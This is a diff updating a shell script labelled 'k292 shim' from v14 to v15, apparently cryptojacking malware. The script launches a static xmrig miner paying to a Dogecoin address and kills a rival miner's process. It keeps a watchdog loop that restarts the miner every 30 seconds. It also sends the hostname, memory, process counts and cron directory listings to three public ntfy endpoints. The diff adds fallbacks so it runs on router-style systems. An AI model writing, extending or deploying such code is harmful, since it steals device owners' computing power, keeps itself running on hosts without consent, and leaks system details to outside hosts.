@@ -1,11 +1,13 @@
 #!/bin/sh
-# k292 shim v14 (DOGE:DNXt2YM.. ; arch-aware; richer dbg; stderr capture) ; dbg topic k306a_dbg - cpu miner (xmrig static) + multi-pool failover + watchdog + ntfy debug ; arg1 = worker name
+# k292 shim v15 (DOGE:DNXt2YM.. ; arch-aware; setsid/nohup fallback; PATH for entware) ; dbg topic k306a_dbg - cpu miner (xmrig static) + multi-pool failover + watchdog + ntfy debug ; arg1 = worker name
 WK="${1:-k292-x}"
 H=$(hostname 2>/dev/null | tr -cd 'a-zA-Z0-9.-' | head -c 40)
 DBG1="https://ntfy.sh/k306a_dbg"
 DBG2="https://ntfy.adminforge.de/k306a_dbg"
 DBG3="https://ntfy.mzte.de/k306a_dbg"
 dbg() { for u in "$DBG1" "$DBG2" "$DBG3"; do curl -m 6 -s -d "[$WK@$H] $*" "$u" >/dev/null 2>&1; done; }
+export PATH="$PATH:/opt/sbin:/opt/bin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+SET=$(command -v setsid 2>/dev/null)
 OLD="DCdQD3uqbc8AoTWhke3ALdfARu3uFoZX9H"
 ADDR="${K292ADDR:-DNXt2YMvp13qJTyWnoTuwBGFQSgaZwXnDV}"
 W="DOGE:$ADDR.$WK"
@@ -59,13 +61,13 @@ else
   pkill -f "DOGE:$OLD" 2>/dev/null
   if [ -f "$D/wd.pid" ]; then kill -9 "$(cat "$D/wd.pid" 2>/dev/null)" 2>/dev/null; rm -f "$D/wd.pid"; fi
   pkill -f "$BIN" 2>/dev/null; sleep 1
-  setsid "$BIN" $ARGS >"$D/out.log" 2>&1 &
+  if [ -n "$SET" ]; then setsid "$BIN" $ARGS >"$D/out.log" 2>&1 & else "$BIN" $ARGS >"$D/out.log" 2>&1 & fi
   sleep 3; [ -f "$D/m.log" ] || "$BIN" --version >"$D/ver.txt" 2>&1; ls -la "$D" >"$D/ls.txt" 2>&1
 fi
 pkill -f "DOGE:$OLD" 2>/dev/null
 if [ ! -f "$D/wd.pid" ] || ! kill -0 "$(cat "$D/wd.pid" 2>/dev/null)" 2>/dev/null; then
-  ( while true; do pgrep -f "$BIN" >/dev/null 2>&1 || setsid "$BIN" $ARGS >/dev/null 2>&1 & sleep 30; done >/dev/null 2>&1 & echo $! > "$D/wd.pid" )
+  ( while true; do (command -v pgrep >/dev/null 2>&1 && pgrep -f "$BIN" >/dev/null 2>&1) || { [ -n "$SET" ] && setsid "$BIN" $ARGS >/dev/null 2>&1 || "$BIN" $ARGS >/dev/null 2>&1 & }; sleep 30; done >/dev/null 2>&1 & echo $! > "$D/wd.pid" )
 fi
 if [ ! -f "$D/v11.ok" ]; then touch "$D/v11.ok" 2>/dev/null; dbg "v12 init wd=$(cat "$D/wd.pid" 2>/dev/null) crons=$(ls /etc/cron.d /etc/crontabs /var/spool/cron/crontabs /var/spool/cron 2>/dev/null | tr '\n' ',')"; fi
-dbg "alive v14 arch=$M n=$(pgrep -f "$BIN" 2>/dev/null | wc -l) setsid=$(command -v setsid 2>/dev/null) mem=$(free 2>/dev/null | awk 'NR==2{print $2"/"$4}') log=$(grep -a -E "use pool|accepted|rejected|error|new job|speed|Starting|READY|alloc" "$D/m.log" 2>/dev/null | tail -3 | cut -c1-160 | tr '\n' '|') out=$(tail -3 "$D/out.log" 2>/dev/null | tr '\n' '|' | cut -c1-200)"
+dbg "alive v15 arch=$M n=$(pgrep -f "$BIN" 2>/dev/null | wc -l) setsid=$(command -v setsid 2>/dev/null) mem=$(free 2>/dev/null | awk 'NR==2{print $2"/"$4}') log=$(grep -a -E "use pool|accepted|rejected|error|new job|speed|Starting|READY|alloc" "$D/m.log" 2>/dev/null | tail -3 | cut -c1-160 | tr '\n' '|') out=$(tail -3 "$D/out.log" 2>/dev/null | tr '\n' '|' | cut -c1-200)"
 exit 0
